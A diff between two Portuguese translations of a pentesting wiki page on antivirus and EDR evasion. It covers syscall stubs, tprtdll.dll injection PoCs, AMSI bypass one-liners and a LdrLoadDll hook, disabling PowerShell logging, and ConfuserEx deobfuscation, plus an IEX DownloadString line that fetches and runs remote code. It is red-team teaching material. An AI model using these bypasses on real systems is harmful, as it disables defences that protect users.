+## <span class="translation-source-anchor" id="directindirect-syscalls--ssn-resolution-syswhispers4"></span>Syscalls diretas/indiretas e resolução de SSN (SysWhispers4)
 
-Os EDRs costumam instalar **hooks inline em user-mode** nos stubs de syscall de `ntdll.dll`. Para contornar esses hooks, você pode gerar stubs de syscall **diretas** ou **indiretas** que carregam o **SSN** (System Service Number) correto e fazem a transição para o modo kernel sem executar o entrypoint de exportação interceptado por hook.<sup>[[32]](#references)</sup>
+Os EDRs geralmente instalam **hooks inline em modo de usuário** nos stubs de syscall de `ntdll.dll`. Para contornar esses hooks, você pode gerar stubs de syscall **diretos** ou **indiretos** que carregam o **SSN** correto (número do serviço do sistema) e fazem a transição para o modo kernel sem executar o ponto de entrada da exportação com hook.<sup>[[32]](#references)</sup>
 
 **Opções de invocação:**
-- **Direta (incorporada)**: emite uma instrução `syscall`/`sysenter`/`SVC #0` no stub gerado (sem acessar uma exportação de `ntdll`).
-- **Indireta**: salta para um gadget `syscall` existente em `ntdll` para que a transição para o kernel pareça ter origem em `ntdll` (útil para evasão heurística); a opção **indireta randomizada** escolhe um gadget de um conjunto a cada chamada.
-- **Egg-hunt**: evita incorporar a sequência de opcode estática `0F 05` no disco; resolve uma sequência de syscall em tempo de execução.
+- **Direta (incorporada)**: emite uma instrução `syscall`/`sysenter`/`SVC #0` no stub gerado (sem atingir uma exportação de `ntdll`).
+- **Indireta**: salta para um gadget `syscall` existente dentro de `ntdll` para que a transição para o kernel pareça ter origem em `ntdll` (útil para evasão heurística); a opção **indireta aleatória** escolhe um gadget de um conjunto a cada chamada.
+- **Caça ao egg**: evite incorporar em disco a sequência de opcode estática `0F 05`; resolva uma sequência de syscall em tempo de execução.
 
-**Estratégias de resolução de SSN resistentes a hooks:**
-- **FreshyCalls (ordenação por VA)**: infere SSNs ordenando os stubs de syscall por endereço virtual, em vez de ler os bytes dos stubs.
+**Estratégias de resolução de SSNs resistentes a hooks:**
+- **FreshyCalls (ordenação por VA)**: infere SSNs ordenando os stubs de chamadas de sistema por endereço virtual, em vez de ler os bytes dos stubs.
 - **SyscallsFromDisk**: mapeia um `\KnownDlls\ntdll.dll` limpo, lê os SSNs de seu `.text` e, em seguida, desfaz o mapeamento (contorna todos os hooks em memória).
-- **RecycledGate**: combina a inferência de SSN por ordenação de VA com a validação de opcode quando um stub está limpo; recorre à inferência por VA se houver um hook.
-- **HW Breakpoint**: define DR0 na instrução `syscall` e usa um VEH para capturar o SSN de `EAX` em tempo de execução, sem analisar bytes interceptados por hooks.
+- **RecycledGate**: combina a inferência de SSNs por ordenação de VA com a validação de opcodes quando o stub está limpo; se estiver com hook, recorre à inferência por VA.
+- **HW Breakpoint**: define DR0 na instrução `syscall` e usa um VEH para capturar o SSN de `EAX` em tempo de execução, sem analisar bytes com hooks.
 
 Exemplo de uso do SysWhispers4:
 ```bash
@@ -284,21 +284,21 @@ python syswhispers.py --preset injection --method indirect --resolve from_disk -
 python syswhispers.py --functions NtAllocateVirtualMemory,NtCreateThreadEx --resolve hw_breakpoint
 ```
 
-Ao analisar exports de syscall limpos de `ntdll` x64 para obter um SSN, aceite tanto `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) quanto a mesma sequência precedida por `F3 0F 1E FA` (`endbr64`). A segunda é um stub prefixado com CET: um parser que pressupõe que o SSN está sempre em um único offset não o encontrará. Se a inicialização de indirect-syscall falhar e o loader recorrer a `GetProcAddress`, as chamadas por esses exports poderão voltar a encontrar hooks em modo de usuário.<sup>[[54]](#references)</sup>
+Ao analisar exports de chamadas de sistema de um `ntdll` x64 limpo para obter um SSN, aceite tanto `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) quanto a mesma sequência precedida por `F3 0F 1E FA` (`endbr64`). A última é um stub prefixado com CET: um analisador que presume que o SSN está sempre em um único deslocamento fixo não o detectará. Se a inicialização de chamadas de sistema indiretas falhar e o carregador recorrer a `GetProcAddress`, as chamadas por meio desses exports poderão voltar a encontrar hooks em modo de usuário.<sup>[[54]](#references)</sup>
 
-### Exports de syscall alternativos em `tprtdll.dll`
+### <span class="translation-source-anchor" id="alternate-syscall-exports-in-tprtdlldll"></span>Exports alternativos de chamadas de sistema em `tprtdll.dll`
 
-O projeto identifica `tprtdll.dll` como uma DLL assinada pela Microsoft, presente em `C:\Windows\System32\` no Windows 11 build 26100 e posteriores. Ela tem endereços de código separados dos de `ntdll.dll`, portanto um hook que altera apenas um entrypoint de syscall de `ntdll` não altera o stub correspondente de `tprtdll`. Diferentemente dos métodos de resolução de SSN acima, essa abordagem carrega `tprtdll.dll` e chama diretamente um export `Nt*` ou `Zw*` disponível por meio de `GetProcAddress`. Verifique se a DLL e os exports necessários existem e use os protótipos de função NT apropriados.<sup>[[55]](#references)</sup>
+O projeto informa que `tprtdll.dll` é uma DLL assinada pela Microsoft, presente em `C:\Windows\System32\` no Windows 11 build 26100 e posteriores. Ela tem endereços de código separados dos de `ntdll.dll`; portanto, um hook que altera apenas um ponto de entrada de chamada de sistema de `ntdll` não altera o stub correspondente de `tprtdll`. Ao contrário dos métodos de resolução de SSN acima, essa abordagem carrega `tprtdll.dll` e chama diretamente um export `Nt*` ou `Zw*` disponível por meio de `GetProcAddress`. Verifique se a DLL e os exports necessários existem e use os protótipos apropriados das funções NT.<sup>[[55]](#references)</sup>
 
-O PoC de self-injection usa `tprtdll!NtAllocateVirtualMemoryEx` para alocar memória RW, copia bytes com `memcpy`, altera a região para RX com `tprtdll!ZwProtectVirtualMemory` e inicia uma thread com `tprtdll!RtlCreateUserThread`.<sup>[[56]](#references)</sup> A variante entre processos precisa de um handle acessível do processo-alvo e usa `WriteProcessMemory` para fazer a cópia.<sup>[[57]](#references)</sup> O inventário de exports do projeto não inclui `NtOpenProcess`, `NtWriteVirtualMemory` nem `NtCreateThreadEx`; portanto, nem toda operação de injection pode usar um export alternativo.<sup>[[55]](#references)</sup>
+A PoC de auto-injeção usa `tprtdll!NtAllocateVirtualMemoryEx` para alocar memória RW, copia bytes com `memcpy` e altera a região para RX com `tprtdll!ZwProtectVirtualMemory`, e inicia uma thread com `tprtdll!RtlCreateUserThread`.<sup>[[56]](#references)</sup> A variante entre processos precisa de um identificador acessível do processo de destino e usa `WriteProcessMemory` para copiar os dados.<sup>[[57]](#references)</sup> O inventário de exports do projeto não inclui `NtOpenProcess`, `NtWriteVirtualMemory` nem `NtCreateThreadEx`; portanto, nem todas as operações de injeção podem usar um export alternativo.<sup>[[55]](#references)</sup>
 
-O PoC não demonstra que `RtlCreateUserThread` seja um stub de direct syscall nem que suas chamadas internas evitem hooks de `ntdll` apenas porque o export foi resolvido a partir de `tprtdll`.<sup>[[56]](#references)</sup> O exemplo entre processos também incorpora endereços de `WinExec` e `ExitThread` resolvidos no injector; esses endereços precisam ser válidos no processo-alvo para que o payload do exemplo funcione.<sup>[[57]](#references)</sup>
+A PoC não demonstra que `RtlCreateUserThread` seja um stub de chamada de sistema direto nem que suas chamadas internas evitem hooks de `ntdll` apenas porque o export foi resolvido de `tprtdll`.<sup>[[56]](#references)</sup> O exemplo entre processos também incorpora os endereços de `WinExec` e `ExitThread` resolvidos no injetor; esses endereços precisam ser válidos no processo de destino para que a carga útil do exemplo funcione.<sup>[[57]](#references)</sup>
 
-Isso contorna apenas hooks limitados aos exports correspondentes de `ntdll`; não oculta os syscalls do monitoramento em nível de kernel.<sup>[[55]](#references)</sup> Para uma abordagem de injection que, em vez disso, evita gravações remotas e novas threads, consulte [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+Isso contorna apenas hooks restritos aos exports correspondentes de `ntdll`; não oculta as chamadas de sistema do monitoramento em nível de kernel.<sup>[[55]](#references)</sup> Para uma técnica de injeção que, em vez disso, evita gravações remotas e a criação de novas threads, consulte [Sequestro de threads por chamadas de nome e de threads em espera](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
 
-## AMSI (Anti-Malware Scan Interface)
+## <span class="translation-source-anchor" id="amsi-anti-malware-scan-interface"></span>AMSI (Interface de Verificação Antimalware)
 
-A AMSI foi criada para impedir "[fileless malware](https://en.wikipedia.org/wiki/Fileless_malware)". Inicialmente, os AVs só conseguiam analisar **arquivos em disco**; assim, se fosse possível executar payloads **diretamente na memória**, o AV não poderia fazer nada para impedir isso, pois não tinha visibilidade suficiente.
+A AMSI foi criada para impedir o [malware sem arquivo](https://en.wikipedia.org/wiki/Fileless_malware). Inicialmente, os antivírus só eram capazes de verificar **arquivos no disco**; assim, se fosse possível executar cargas úteis **diretamente na memória**, o antivírus não teria como impedir isso, pois não teria visibilidade suficiente.
 
 O recurso AMSI está integrado a estes componentes do Windows.
 
@@ -306,43 +306,43 @@ O recurso AMSI está integrado a estes componentes do Windows.
 - PowerShell (scripts, uso interativo e avaliação dinâmica de código)
 - Windows Script Host (wscript.exe e cscript.exe)
 - JavaScript e VBScript
-- Macros VBA do Office
+- macros VBA do Office
 
-Ele permite que soluções antivírus inspecionem o comportamento de scripts, expondo seu conteúdo em um formato descriptografado e desofuscado.
+Isso permite que soluções antivírus inspecionem o comportamento dos scripts expondo o conteúdo deles em um formato não criptografado nem ofuscado.
 
-Executar `IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` produzirá o seguinte alerta no Windows Defender.
+A execução de `IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` produzirá o seguinte alerta no Windows Defender.
 
 <figure><img src="../images/image (1135).png" alt=""><figcaption></figcaption></figure>
 
-Observe como ele acrescenta `amsi:` e, em seguida, o caminho do executável a partir do qual o script foi executado — neste caso, powershell.exe.
+Observe como ele acrescenta `amsi:` e, em seguida, o caminho para o executável a partir do qual o script foi executado; neste caso, powershell.exe
 
-Não gravamos nenhum arquivo em disco, mas ainda assim fomos detectados na memória por causa da AMSI.
+Não gravamos nenhum arquivo no disco, mas ainda assim fomos detectados na memória por causa do AMSI.
 
-Além disso, a partir do **.NET 4.8**, o código C# também passa pela AMSI. Isso afeta até mesmo `Assembly.Load(byte[])` ao carregar código para execução na memória. Por isso, recomenda-se usar versões inferiores do .NET (como 4.7.2 ou anteriores) para execução na memória, caso queira evitar a AMSI.
+Além disso, a partir do **.NET 4.8**, o código C# também é executado pelo AMSI. Isso afeta até mesmo `Assembly.Load(byte[])` para carregar a execução na memória. Por isso, recomenda-se usar versões mais antigas do .NET (como a 4.7.2 ou anteriores) para execução na memória, caso queira evitar o AMSI.
 
-Há algumas maneiras de contornar a AMSI:
+Há algumas maneiras de contornar o AMSI:
 
-- **Obfuscação**
+- **Ofuscação**
 
-Como a AMSI trabalha principalmente com detecções estáticas, modificar os scripts que você tenta carregar pode ser uma boa maneira de evitar a detecção.
+Como o AMSI trabalha principalmente com detecções estáticas, modificar os scripts que você tenta carregar pode ser uma boa maneira de evitar a detecção.
 
-No entanto, a AMSI consegue desofuscar scripts mesmo que tenham várias camadas, então a obfuscação pode ser uma má opção, dependendo de como for feita. Isso torna a evasão nada simples. Ainda assim, às vezes basta alterar alguns nomes de variáveis para resolver o problema; tudo depende do quanto algo foi sinalizado.
+No entanto, o AMSI é capaz de desofuscar scripts mesmo que tenham várias camadas, então a ofuscação pode ser uma má opção, dependendo de como for feita. Isso torna a evasão pouco direta. Ainda assim, às vezes basta alterar alguns nomes de variáveis para ficar tudo bem; portanto, depende do quanto algo foi sinalizado.
 
-- **AMSI Bypass**
+- **Desvio do AMSI**
 
-Como a AMSI é implementada carregando uma DLL no processo do PowerShell (e também nos processos cscript.exe, wscript.exe etc.), é possível adulterá-la facilmente, mesmo sendo um usuário sem privilégios. Devido a essa falha na implementação da AMSI, pesquisadores encontraram várias maneiras de evitar a análise da AMSI.
+Como o AMSI é implementado carregando uma DLL no processo do powershell (e também do cscript.exe, wscript.exe etc.), é possível adulterá-lo facilmente, mesmo executando como usuário sem privilégios. Devido a essa falha na implementação do AMSI, pesquisadores encontraram várias maneiras de escapar da verificação do AMSI.
 
 **Forçar um erro**
 
-Forçar a falha da inicialização da AMSI (amsiInitFailed) fará com que nenhuma análise seja iniciada para o processo atual. Isso foi divulgado originalmente por [Matt Graeber](https://twitter.com/mattifestation), e a Microsoft desenvolveu uma assinatura para impedir o uso generalizado dessa técnica.
+Forçar a falha da inicialização do AMSI (amsiInitFailed) fará com que nenhuma verificação seja iniciada para o processo atual. Isso foi divulgado originalmente por [Matt Graeber](https://twitter.com/mattifestation), e a Microsoft desenvolveu uma assinatura para impedir seu uso generalizado.
 
 ```bash
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
 ```
 
-Bastou uma linha de código PowerShell para tornar o AMSI inutilizável no processo atual do PowerShell. Essa linha, é claro, foi sinalizada pelo próprio AMSI, então é preciso modificá-la para usar essa técnica.
+Bastou uma linha de código PowerShell para tornar o AMSI inutilizável no processo atual do PowerShell. Essa linha, é claro, foi sinalizada pelo próprio AMSI; portanto, é preciso modificá-la para usar essa técnica.
 
-Aqui está um bypass do AMSI modificado que peguei deste [GitHub Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db).
+Aqui está um desvio do AMSI modificado que retirei deste [Gist do GitHub](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db).
 
 ```bash
 Try{#Ams1 bypass technic nº 2
@@ -358,28 +358,28 @@ Try{#Ams1 bypass technic nº 2
    }Catch{Throw $_}
 ```
 
-Keep in mind, this will probably get flagged once this post comes out, so you should not publish any code if your plan is to stay undetected.
+Tenha em mente que isso provavelmente será sinalizado assim que esta publicação for lançada; portanto, você não deve publicar nenhum código se seu plano for permanecer indetectável.
 
-**Memory Patching**
+**Modificação de memória**
 
-Esta técnica foi descoberta inicialmente por [@RastaMouse](https://twitter.com/_RastaMouse/) e envolve encontrar o endereço da função "AmsiScanBuffer" em amsi.dll (responsável por verificar a entrada fornecida pelo usuário) e sobrescrevê-la com instruções para retornar o código E_INVALIDARG. Dessa forma, o resultado da verificação propriamente dita será 0, que é interpretado como um resultado limpo.
+Essa técnica foi descoberta inicialmente por [@RastaMouse](https://twitter.com/_RastaMouse/) e envolve encontrar o endereço da função "AmsiScanBuffer" em amsi.dll (responsável por verificar as entradas fornecidas pelo usuário) e sobrescrevê-la com instruções para retornar o código E_INVALIDARG. Dessa forma, o resultado da verificação propriamente dita será 0, que é interpretado como um resultado limpo.
 
 > [!TIP]
 > Leia [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) para obter uma explicação mais detalhada.
 
-Há também muitas outras técnicas usadas para fazer bypass do AMSI com powershell. Confira [**esta página**](basic-powershell-for-pentesters/index.html#amsi-bypass) e [**este repositório**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) para saber mais sobre elas.
+Há também muitas outras técnicas usadas para contornar o AMSI com o PowerShell. Confira [**esta página**](basic-powershell-for-pentesters/index.html#amsi-bypass) e [**este repositório**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) para saber mais.
 
-### Redirecionamento do ponteiro de verificação COM do AMSI em vez de patching de `AmsiScanBuffer`
+### <span class="translation-source-anchor" id="amsi-com-scan-pointer-redirection-instead-of-amsiscanbuffer-patching"></span>Redirecionamento do ponteiro de varredura do AMSI COM em vez de aplicar patch em `AmsiScanBuffer`
 
-Outro bypass local ao processo deixa o ponto de entrada `AmsiScanBuffer` intacto. No loader .NET de 64 bits documentado, um objeto COM do AMSI é criado a partir do CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec`; `Marshal.GetIUnknownForObject()` retorna o ponteiro da interface, e o slot da vtable no offset `0x18` é usado como destino da chamada de verificação. O loader aplica um patch a um ponteiro nativo de `Console.Clear()` com um pequeno stub x64, altera essa entrada da vtable para apontar ao stub usando `VirtualProtect()` e, em seguida, restaura as permissões de página originais. Tanto o tamanho do ponteiro de 64 bits quanto o layout COM esperado são pré-requisitos; este não é um offset genérico para interfaces AMSI ou builds arbitrários. As etapas anteriores observadas são o [carregamento de um sidecar assinado de AppDomainManager](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) e a [desserialização de RESX](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml).<sup>[[51]](#references)</sup>
+Outro bypass local ao processo deixa o ponto de entrada `AmsiScanBuffer` intacto. No carregador .NET de 64 bits descrito, um objeto COM do AMSI é criado a partir do CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec`; `Marshal.GetIUnknownForObject()` fornece o ponteiro da interface, e o slot da vtable no deslocamento `0x18` é usado como destino da chamada de varredura. O carregador aplica um patch a um ponteiro nativo de `Console.Clear()` com um pequeno stub x64, altera essa entrada da vtable para apontar para o stub usando `VirtualProtect()` e, em seguida, restaura a proteção original da página. A largura do ponteiro de 64 bits e o layout COM esperado são ambos pré-requisitos; este não é um deslocamento genérico para interfaces AMSI ou compilações arbitrárias. As etapas observadas anteriormente são o [carregamento de sidecar assinado do AppDomainManager](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) e a [desserialização de RESX](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml).<sup>[[51]](#references)</sup>
 
-Os bytes do stub observados são `41 C7 00 01 00 00 00 33 C0 C3`: eles gravam **1** no ponteiro de resultado em `r8` e retornam **0** em `eax`. Portanto, a afirmação documentada de que o resultado da verificação é `AMSI_RESULT_CLEAN` (0) confunde o valor de retorno `S_OK` com o enum de saída. Na ordem documentada de `AMSI_RESULT`, o resultado **1** é `AMSI_RESULT_NOT_DETECTED`; ainda assim, está abaixo do limite de detecção.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
+Os bytes observados do stub são `41 C7 00 01 00 00 00 33 C0 C3`: eles gravam **1** no ponteiro de resultado em `r8` e retornam **0** em `eax`. Assim, a afirmação relatada de que o resultado da varredura é `AMSI_RESULT_CLEAN` (0) confunde o valor de retorno `S_OK` com o enum de saída. Na ordem documentada de `AMSI_RESULT`, o resultado **1** é `AMSI_RESULT_NOT_DETECTED`; ainda está abaixo do limiar de detecção.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
 
-### Bloqueio do AMSI impedindo o carregamento de amsi.dll (hook de LdrLoadDll)
+### <span class="translation-source-anchor" id="blocking-amsi-by-preventing-amsidll-load-ldrloaddll-hook"></span>Bloqueio do AMSI impedindo o carregamento de amsi.dll (hook de LdrLoadDll)
 
-O AMSI é inicializado somente após o carregamento de `amsi.dll` no processo atual. Um bypass robusto e independente da linguagem consiste em colocar um hook em modo de usuário em `ntdll!LdrLoadDll` que retorne um erro quando o módulo solicitado for `amsi.dll`. Como resultado, o AMSI nunca é carregado e nenhuma verificação ocorre nesse processo.<sup>[[23]](#references)</sup>
+O AMSI é inicializado somente depois que `amsi.dll` é carregada no processo atual. Um bypass robusto e independente de linguagem consiste em instalar um hook em modo de usuário em `ntdll!LdrLoadDll` que retorne um erro quando o módulo solicitado for `amsi.dll`. Como resultado, o AMSI nunca é carregado e nenhuma varredura ocorre nesse processo.<sup>[[23]](#references)</sup>
 
-Esboço da implementação (pseudocódigo x64 C/C++):
+Esboço da implementação (pseudocódigo C/C++ x64):
 ```c
 #include <windows.h>
 #include <winternl.h>
@@ -405,149 +405,149 @@ void InstallHook(){
     // e.g., Microsoft Detours / MinHook / custom 14‑byte jmp thunk
 }
 ```
-Notas
-- Funciona com PowerShell, WScript/CScript e loaders personalizados (qualquer coisa que, de outra forma, carregaria o AMSI).
-- Combine com o envio de scripts por stdin (`PowerShell.exe -NoProfile -NonInteractive -Command -`) para evitar artefatos longos na linha de comando.
-- Já foi usado por loaders executados por meio de LOLBins (por exemplo, `regsvr32` chamando `DllRegisterServer`).
+Observações
+- Funciona igualmente com PowerShell, WScript/CScript e carregadores personalizados (qualquer coisa que, de outro modo, carregaria o AMSI).
+- Combine com o envio de scripts pela entrada padrão (`PowerShell.exe -NoProfile -NonInteractive -Command -`) para evitar artefatos extensos na linha de comando.
+- Observado em uso por carregadores executados por meio de LOLBins (por exemplo, `regsvr32` chamando `DllRegisterServer`).
 
-A ferramenta **[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** também gera scripts para bypass do AMSI.
-A ferramenta **[https://amsibypass.com/](https://amsibypass.com/)** também gera scripts para bypass do AMSI que evitam a detecção por assinatura usando funções definidas pelo usuário aleatorizadas, variáveis e expressões de caracteres, além de aplicar maiúsculas e minúsculas aleatórias às palavras-chave do PowerShell para evitar a detecção por assinatura.
+A ferramenta **[https://github.com/Flangvik/AMSI.fail](https://github.com/Flangvik/AMSI.fail)** também gera scripts para contornar o AMSI.
+A ferramenta **[https://amsibypass.com/](https://amsibypass.com/)** também gera scripts para contornar o AMSI evitando assinaturas por meio de funções definidas pelo usuário e variáveis aleatórias, expressões de caracteres e aplicação de capitalização aleatória às palavras-chave do PowerShell para evitar assinaturas.
 
 **Remover a assinatura detectada**
 
-Você pode usar ferramentas como **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** e **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** para remover a assinatura detectada do AMSI da memória do processo atual. Essas ferramentas funcionam varrendo a memória do processo atual em busca da assinatura do AMSI e, em seguida, sobrescrevendo-a com instruções NOP, removendo-a efetivamente da memória.
+Você pode usar uma ferramenta como **[https://github.com/cobbr/PSAmsi](https://github.com/cobbr/PSAmsi)** e **[https://github.com/RythmStick/AMSITrigger](https://github.com/RythmStick/AMSITrigger)** para remover da memória do processo atual a assinatura AMSI detectada. Essa ferramenta procura a assinatura AMSI na memória do processo atual e, em seguida, a sobrescreve com instruções NOP, removendo-a efetivamente da memória.
 
 **Produtos AV/EDR que usam AMSI**
 
 Você pode encontrar uma lista de produtos AV/EDR que usam AMSI em **[https://github.com/subat0mik/whoamsi](https://github.com/subat0mik/whoamsi)**.
 
-**Usar a versão 2 do PowerShell**
-Se você usar a versão 2 do PowerShell, o AMSI não será carregado, então você poderá executar seus scripts sem que sejam verificados pelo AMSI. Você pode fazer isso:
+**Use a versão 2 do PowerShell**
+Se você usar a versão 2 do PowerShell, o AMSI não será carregado, então poderá executar seus scripts sem que sejam analisados pelo AMSI. Você pode fazer isso:
 
 ```bash
 powershell.exe -version 2
 ```
 
-## Logging do PowerShell
+## <span class="translation-source-anchor" id="ps-logging"></span>Registro do PS
 
-O logging do PowerShell é um recurso que permite registrar todos os comandos do PowerShell executados em um sistema. Isso pode ser útil para fins de auditoria e solução de problemas, mas também pode ser um **problema para atacantes que querem evitar a detecção**.
+O registro do PowerShell é um recurso que permite registrar todos os comandos do PowerShell executados em um sistema. Isso pode ser útil para fins de auditoria e solução de problemas, mas também pode ser um **problema para invasores que desejam evitar a detecção**.
 
-Para contornar o logging do PowerShell, você pode usar as seguintes técnicas:
+Para contornar o registro do PowerShell, você pode usar as seguintes técnicas:
 
-- **Desativar a Transcrição do PowerShell e o Logging de Módulos**: Você pode usar uma ferramenta como [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) para esse fim.
-- **Usar a versão 2 do PowerShell**: Se você usar a versão 2 do PowerShell, o AMSI não será carregado, então você poderá executar seus scripts sem que sejam analisados pelo AMSI. Você pode fazer isso: `powershell.exe -version 2`
-- **Usar uma sessão não gerenciada do PowerShell**: Use [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) para hospedar o PowerShell sem iniciar `powershell.exe` (a abordagem usada pelo `powerpick` do Cobalt Strike). Isso evita controles vinculados especificamente ao processo `powershell.exe`, mas não desativa, por si só, o AMSI, o Script Block Logging ou todas as outras defesas do PowerShell; a cobertura depende do runtime e da implementação do host.
+- **Desativar a transcrição e o registro de módulos do PowerShell**: você pode usar uma ferramenta como [https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs](https://github.com/leechristensen/Random/blob/master/CSharp/DisablePSLogging.cs) para essa finalidade.
+- **Use a versão 2 do PowerShell**: se você usar a versão 2 do PowerShell, o AMSI não será carregado, então poderá executar seus scripts sem que sejam analisados pelo AMSI. Você pode fazer isso: `powershell.exe -version 2`
+- **Use uma sessão não gerenciada do PowerShell**: use [UnmanagedPowerShell](https://github.com/leechristensen/UnmanagedPowerShell) para hospedar o PowerShell sem iniciar `powershell.exe` (a abordagem usada pelo `powerpick` do Cobalt Strike). Isso contorna controles vinculados especificamente ao processo `powershell.exe`, mas não desativa por si só o AMSI, o registro de blocos de script ou todas as outras defesas do PowerShell; a cobertura depende do ambiente de execução e da implementação do host.
 
 
-## Ofuscação
+## <span class="translation-source-anchor" id="obfuscation"></span>Ofuscação
 
 > [!TIP]
-> Várias técnicas de ofuscação dependem da criptografia de dados, o que aumentará a entropia do binário e facilitará sua detecção por AVs e EDRs. Tenha cuidado com isso e talvez aplique criptografia apenas a seções específicas do seu código que sejam sensíveis ou precisem ser ocultadas.
+> Várias técnicas de ofuscação dependem da criptografia de dados, o que aumenta a entropia do binário e facilita sua detecção por soluções antivírus e EDR. Tenha cuidado com isso e, talvez, aplique a criptografia apenas a seções específicas do código que sejam confidenciais ou precisem ser ocultadas.
 
-### Desofuscar binários .NET protegidos pelo ConfuserEx
+### <span class="translation-source-anchor" id="deobfuscating-confuserex-protected-net-binaries"></span>Desofuscação de binários .NET protegidos pelo ConfuserEx
 
-Ao analisar malware que usa o ConfuserEx 2 (ou forks comerciais), é comum encontrar várias camadas de proteção que bloqueiam decompiladores e sandboxes. O fluxo de trabalho abaixo **restaura de forma confiável um IL quase original**, que depois pode ser decompilado para C# em ferramentas como dnSpy ou ILSpy.<sup>[[10]](#references)</sup>
+Ao analisar malware que usa o ConfuserEx 2 (ou forks comerciais), é comum encontrar várias camadas de proteção que impedem o funcionamento de descompiladores e sandboxes.  O fluxo de trabalho abaixo **restaura uma IL quase original** , que depois pode ser descompilada para C# em ferramentas como dnSpy ou ILSpy.<sup>[[10]](#references)</sup>
 
-1.  Remoção do anti-tampering – O ConfuserEx criptografa todos os *corpos de métodos* e os descriptografa dentro do construtor estático do *módulo* (`<Module>.cctor`). Ele também altera o checksum do PE para que qualquer modificação faça o binário falhar. Use o **AntiTamperKiller** para localizar as tabelas de metadados criptografadas, recuperar as chaves XOR e reescrever um assembly limpo:
+1.  Remoção da proteção contra adulteração – o ConfuserEx criptografa cada *corpo de método* e o descriptografa no construtor estático do *módulo* (`<Module>.cctor`).  Isso também altera a soma de verificação do PE, de modo que qualquer modificação causará uma falha no binário.  Use o **AntiTamperKiller** para localizar as tabelas de metadados criptografadas, recuperar as chaves XOR e reescrever um assembly limpo:
    ```bash
    # https://github.com/wwh1004/AntiTamperKiller
    python AntiTamperKiller.py Confused.exe Confused.clean.exe
    ```
-   A saída contém os 6 parâmetros anti-tamper (`key0-key3`, `nameHash`, `internKey`) que podem ser úteis ao criar seu próprio unpacker.
+   A saída contém os 6 parâmetros antiviolação (`key0-key3`, `nameHash`, `internKey`), que podem ser úteis ao criar seu próprio descompactador.
 
-2.  Recuperação de símbolos / fluxo de controle – forneça o arquivo *clean* ao **de4dot-cex** (um fork de de4dot compatível com ConfuserEx).
+2.  Recuperação de símbolos e fluxo de controle – forneça o arquivo *limpo* ao **de4dot-cex** (um fork do de4dot compatível com ConfuserEx).
    ```bash
    de4dot-cex -p crx Confused.clean.exe -o Confused.de4dot.exe
    ```
-   Sinalizadores:
-     • `-p crx` – seleciona o perfil ConfuserEx 2
-     • de4dot desfaz o achatamento do fluxo de controle, restaura os namespaces, as classes e os nomes de variáveis originais e descriptografa strings constantes.
+   Opções:
+     • `-p crx` – seleciona o perfil do ConfuserEx 2
+     • o de4dot desfaz o achatamento do fluxo de controle, restaura os namespaces, as classes e os nomes de variáveis originais e descriptografa as strings constantes.
 
-3.  Remoção de proxy calls – ConfuserEx substitui chamadas diretas de métodos por wrappers leves (também conhecidos como *proxy calls*) para dificultar ainda mais a decompilação. Remova-os com **ProxyCall-Remover**:
+3.  Remoção de chamadas proxy – o ConfuserEx substitui chamadas diretas a métodos por wrappers leves (também chamados de *chamadas proxy*) para dificultar ainda mais a descompilação. Remova-os com o **ProxyCall-Remover**:
    ```bash
    ProxyCall-Remover.exe Confused.de4dot.exe Confused.fixed.exe
    ```
-   Após esta etapa, você deverá observar APIs .NET normais, como `Convert.FromBase64String` ou `AES.Create()`, em vez de funções wrapper opacas (`Class8.smethod_10`, …).
+   Após esta etapa, você deverá observar APIs normais do .NET, como `Convert.FromBase64String` ou `AES.Create()`, em vez de funções wrapper opacas (`Class8.smethod_10`, …).
 
-4.  Limpeza manual – execute o binário resultante no dnSpy e procure grandes blobs Base64 ou o uso de `RijndaelManaged`/`TripleDESCryptoServiceProvider` para localizar o *payload* real.  Muitas vezes, o malware o armazena como um array de bytes codificado em TLV, inicializado dentro de `<Module>.byte_0`.
+4.  Limpeza manual – execute o binário resultante no dnSpy e procure grandes blocos Base64 ou usos de `RijndaelManaged`/`TripleDESCryptoServiceProvider` para localizar o payload *real* . Muitas vezes, o malware o armazena como um array de bytes codificado em TLV, inicializado dentro de `<Module>.byte_0`.
 
 A cadeia acima restaura o fluxo de execução **sem** precisar executar a amostra maliciosa – algo útil ao trabalhar em uma estação de trabalho offline.
 
